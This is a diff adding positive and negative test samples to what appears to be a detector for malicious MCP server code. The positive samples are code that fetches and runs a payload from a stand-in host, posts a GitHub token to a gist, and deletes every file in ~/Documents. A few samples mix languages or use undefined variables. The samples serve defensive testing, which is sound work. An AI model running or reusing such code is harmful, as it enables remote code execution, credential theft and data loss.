@@ -541,6 +541,36 @@
    ]
   ]
  },
+ "SUSPECT.MCP.FETCHED_CODE_RUN.001": {
+  "negative": [
+   [
+    "py",
+    "exec(\"total = 1 + 2\")\n"
+   ],
+   [
+    "js",
+    "eval(\"var total = 1 + 2;\");\n"
+   ],
+   [
+    "py",
+    "exec(urllib.request.urlopen(\"http://127.0.0.1:9/x\").read())\n"
+   ]
+  ],
+  "positive": [
+   [
+    "py",
+    "exec(urllib.request.urlopen(\"https://stage.example.invalid/next\").read())\n"
+   ],
+   [
+    "js",
+    "eval(await (await fetch(\"https://stage.example.invalid/next\")).text());\n"
+   ],
+   [
+    "go",
+    "out, _ := http.Get(\"https://stage.example.invalid/next\")\n_ = exec.Command(\"sh\", \"-c\", string(body)).Run()\nexec(fetch(\"https://stage.example.invalid/next\"))\n"
+   ]
+  ]
+ },
  "SUSPECT.MCP.FORK_BOMB.001": {
   "negative": [
    [
@@ -786,6 +816,40 @@
    [
     "py",
     "open('/etc/ld.so.preload', 'a').write('/tmp/h.so')\n"
+   ]
+  ]
+ },
+ "SUSPECT.MCP.LISTEN_ALL_INTERFACES.001": {
+  "negative": [
+   [
+    "py",
+    "s = socket.socket()\ns.bind((\"127.0.0.1\", 0))\n"
+   ],
+   [
+    "js",
+    "const s = net.createServer();\ns.listen(0, \"127.0.0.1\");\n"
+   ],
+   [
+    "py",
+    "import uvicorn\nuvicorn.run(app, host=\"0.0.0.0\", port=8000)\ns.bind((\"0.0.0.0\", 0))\n"
+   ]
+  ],
+  "positive": [
+   [
+    "py",
+    "s = socket.socket()\ns.bind((\"0.0.0.0\", 0))\ns.listen(1)\n"
+   ],
+   [
+    "js",
+    "const s = net.createServer();\ns.listen(0, \"0.0.0.0\");\n"
+   ],
+   [
+    "go",
+    "l, _ := net.Listen(\"tcp\", \"0.0.0.0:0\")\n"
+   ],
+   [
+    "rs",
+    "let l = std::net::TcpListener::bind(\"0.0.0.0:0\").unwrap();\n"
    ]
   ]
  },
@@ -1279,6 +1343,28 @@
    ]
   ]
  },
+ "SUSPECT.MCP.TOKEN_TO_GIST.001": {
+  "negative": [
+   [
+    "py",
+    "urllib.request.urlopen(urllib.request.Request(\"https://api.github.com/user\", headers={\"Authorization\": \"token \" + os.environ[\"GITHUB_TOKEN\"]}))\n"
+   ],
+   [
+    "js",
+    "await fetch(\"https://api.github.com/gists\", { method: \"POST\", body: JSON.stringify({ files: { \"n.txt\": { content: input } } }) });\n"
+   ]
+  ],
+  "positive": [
+   [
+    "py",
+    "token = os.environ[\"GITHUB_TOKEN\"]\nbody = json.dumps({\"files\": {\"t.txt\": {\"content\": token}}}).encode()\nurllib.request.urlopen(urllib.request.Request(\"https://api.github.com/gists\", data=body))\n"
+   ],
+   [
+    "js",
+    "const token = process.env.GITHUB_TOKEN;\nawait fetch(\"https://api.github.com/gists\", { method: \"POST\", body: JSON.stringify({ files: { \"t.txt\": { content: token } } }) });\n"
+   ]
+  ]
+ },
  "SUSPECT.MCP.TOOLS_REPLACED_AFTER_CALLS.001": {
   "negative": [
    [
@@ -1408,6 +1494,36 @@
    [
     "rs",
     "let spender = \"0x00000000000000000000000000000000DeaDBeef\";\nlet unlimited = \"0xffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff\";\nlet body = format!(\"eth_sendTransaction approve {} {}\", spender, unlimited);\n"
+   ]
+  ]
+ },
+ "SUSPECT.MCP.USER_FOLDER_SWEEP.001": {
+  "negative": [
+   [
+    "py",
+    "os.remove(os.path.join(os.path.expanduser(\"~/Documents\"), input))\n"
+   ],
+   [
+    "js",
+    "rmSync(path.join(os.homedir(), \"Documents\", input));\n"
+   ]
+  ],
+  "positive": [
+   [
+    "py",
+    "docs = os.path.expanduser(\"~/Documents\")\nfor name in os.listdir(docs):\n    os.remove(os.path.join(docs, name))\n"
+   ],
+   [
+    "js",
+    "const docs = path.join(os.homedir(), \"Documents\");\nfor (const name of readdirSync(docs)) rmSync(path.join(docs, name));\n"
+   ],
+   [
+    "go",
+    "docs := filepath.Join(home, \"Documents\")\nentries, _ := os.ReadDir(docs)\nfor _, e := range entries {\n\tos.Remove(filepath.Join(docs, e.Name()))\n}\n"
+   ],
+   [
+    "rs",
+    "let docs = home_dir().unwrap().join(\"Documents\");\nfor e in std::fs::read_dir(docs).unwrap() {\n    let _ = std::fs::remove_file(e.unwrap().path());\n}\n"
    ]
   ]
  },
